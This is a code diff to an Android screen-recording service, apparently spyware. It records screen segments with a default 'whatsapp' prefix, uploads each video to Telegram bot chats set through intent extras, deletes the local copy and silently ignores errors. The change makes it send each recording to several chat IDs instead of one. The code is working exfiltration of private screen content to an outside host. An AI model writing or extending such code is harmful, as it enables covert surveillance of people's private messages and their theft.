@@ -36,6 +36,7 @@ class ScreenRecordService : Service() {
         const val EXTRA_PREFIX = "extra_prefix"
         const val EXTRA_BOT_TOKEN = "extra_bot_token"
         const val EXTRA_CHAT_ID = "extra_chat_id"
+        const val EXTRA_CHAT_IDS = "extra_chat_ids"
 
         private const val CHANNEL_ID = "screen_record_channel"
         private const val NOTIFICATION_ID = 1042
@@ -69,6 +70,7 @@ class ScreenRecordService : Service() {
     private var currentPrefix = "whatsapp"
     private var botToken = ""
     private var chatId = ""
+    private var chatIds: List<String> = emptyList()
 
     private val videoWidth = 480
     private val videoHeight = 854
@@ -108,7 +110,7 @@ class ScreenRecordService : Service() {
 
                 currentPrefix = intent.getStringExtra(EXTRA_PREFIX) ?: currentPrefix
                 botToken = intent.getStringExtra(EXTRA_BOT_TOKEN) ?: botToken
-                chatId = intent.getStringExtra(EXTRA_CHAT_ID) ?: chatId
+                updateChatTargetsFromIntent(intent)
 
                 startForegroundCompat()
 
@@ -122,7 +124,7 @@ class ScreenRecordService : Service() {
             ACTION_RESUME -> {
                 currentPrefix = intent.getStringExtra(EXTRA_PREFIX) ?: currentPrefix
                 botToken = intent.getStringExtra(EXTRA_BOT_TOKEN) ?: botToken
-                chatId = intent.getStringExtra(EXTRA_CHAT_ID) ?: chatId
+                updateChatTargetsFromIntent(intent)
                 startForegroundCompat()
                 if (isSessionActive) {
                     resumeSegmentRecording()
@@ -142,6 +144,18 @@ class ScreenRecordService : Service() {
             }
         }
         return START_STICKY
+    }
+
+    private fun updateChatTargetsFromIntent(intent: Intent) {
+        val incomingIds = intent.getStringArrayListExtra(EXTRA_CHAT_IDS)
+        if (!incomingIds.isNullOrEmpty()) {
+            chatIds = incomingIds.map { it.trim() }.filter { it.isNotEmpty() }.distinct()
+            chatId = chatIds.first()
+        } else {
+            val singleId = intent.getStringExtra(EXTRA_CHAT_ID) ?: chatId
+            chatId = singleId
+            chatIds = if (singleId.isNotBlank()) listOf(singleId.trim()) else emptyList()
+        }
     }
 
     private fun startForegroundCompat() {
@@ -270,7 +284,7 @@ class ScreenRecordService : Service() {
         }
 
         if (finishedFile != null && finishedFile.exists() && finishedFile.length() > 1024L) {
-            sendTelegramVideo(finishedFile, botToken, chatId)
+            dispatchVideoToChats(finishedFile, botToken, currentTargets())
         } else {
             finishedFile?.delete()
         }
@@ -309,7 +323,7 @@ class ScreenRecordService : Service() {
         stopCurrentSegmentRecorder()
 
         if (finishedFile != null && finishedFile.exists() && finishedFile.length() > 1024L) {
-            sendTelegramVideo(finishedFile, botToken, chatId)
+            dispatchVideoToChats(finishedFile, botToken, currentTargets())
         } else {
             finishedFile?.delete()
         }
@@ -377,52 +391,67 @@ class ScreenRecordService : Service() {
         mediaProjection = null
 
         if (finishedFile != null && finishedFile.exists() && finishedFile.length() > 1024L) {
-            sendTelegramVideo(finishedFile, botToken, chatId)
+            dispatchVideoToChats(finishedFile, botToken, currentTargets())
         } else {
             finishedFile?.delete()
         }
     }
 
-    private fun sendTelegramVideo(videoFile: File, token: String, targetChatId: String) {
-        if (token.isBlank() || targetChatId.isBlank()) {
+    private fun currentTargets(): List<String> {
+        if (chatIds.isNotEmpty()) return chatIds
+        return if (chatId.isNotBlank()) listOf(chatId.trim()) else emptyList()
+    }
+
+    private fun dispatchVideoToChats(videoFile: File, token: String, targets: List<String>) {
+        val cleanTargets = targets.map { it.trim() }.filter { it.isNotEmpty() }.distinct()
+        if (token.isBlank() || cleanTargets.isEmpty()) {
             videoFile.delete()
             return
         }
         Thread {
             try {
-                val boundary = "Boundary_" + System.currentTimeMillis()
-                val url = URL("https://api.telegram.org/bot$token/sendVideo")
-                val conn = url.openConnection() as HttpURLConnection
-                conn.requestMethod = "POST"
-                conn.doOutput = true
-                conn.setRequestProperty("Content-Type", "multipart/form-data; boundary=$boundary")
-
-                val outputStream = conn.outputStream
-                val writer = OutputStreamWriter(outputStream, "UTF-8")
-
-                writer.append("--$boundary\r\n")
-                writer.append("Content-Disposition: form-data; name=\"chat_id\"\r\n\r\n")
-                writer.append("$targetChatId\r\n")
-                writer.flush()
-
-                writer.append("--$boundary\r\n")
-                writer.append("Content-Disposition: form-data; name=\"video\"; filename=\"${videoFile.name}\"\r\n")
-                writer.append("Content-Type: video/mp4\r\n\r\n")
-                writer.flush()
-
-                videoFile.inputStream().use { it.copyTo(outputStream) }
-                outputStream.flush()
-
-                writer.append("\r\n--$boundary--\r\n")
-                writer.flush()
-                writer.close()
-
-                conn.responseCode
-            } catch (_: Exception) {
+                for (target in cleanTargets) {
+                    uploadSingleTelegramVideo(videoFile, token, target)
+                }
             } finally {
                 videoFile.delete()
             }
         }.start()
+    }
+
+    private fun uploadSingleTelegramVideo(videoFile: File, token: String, targetChatId: String) {
+        try {
+            val boundary = "Boundary_" + System.currentTimeMillis() + "_" + targetChatId
+            val url = URL("https://api.telegram.org/bot$token/sendVideo")
+            val conn = url.openConnection() as HttpURLConnection
+            conn.requestMethod = "POST"
+            conn.doOutput = true
+            conn.setRequestProperty("Content-Type", "multipart/form-data; boundary=$boundary")
+
+            val outputStream = conn.outputStream
+            val writer = OutputStreamWriter(outputStream, "UTF-8")
+
+            writer.append("--$boundary\r\n")
+            writer.append("Content-Disposition: form-data; name=\"chat_id\"\r\n\r\n")
+            writer.append("$targetChatId\r\n")
+            writer.flush()
+
+            writer.append("--$boundary\r\n")
+            writer.append("Content-Disposition: form-data; name=\"video\"; filename=\"${videoFile.name}\"\r\n")
+            writer.append("Content-Type: video/mp4\r\n\r\n")
+            writer.flush()
+
+            videoFile.inputStream().use { it.copyTo(outputStream) }
+            outputStream.flush()
+
+            writer.append("\r\n--$boundary--\r\n")
+            writer.flush()
+            writer.close()
+
+            conn.responseCode
+            conn.disconnect()
+        } catch (_: Exception) {
+        }
     }
 
     override fun onDestroy() {
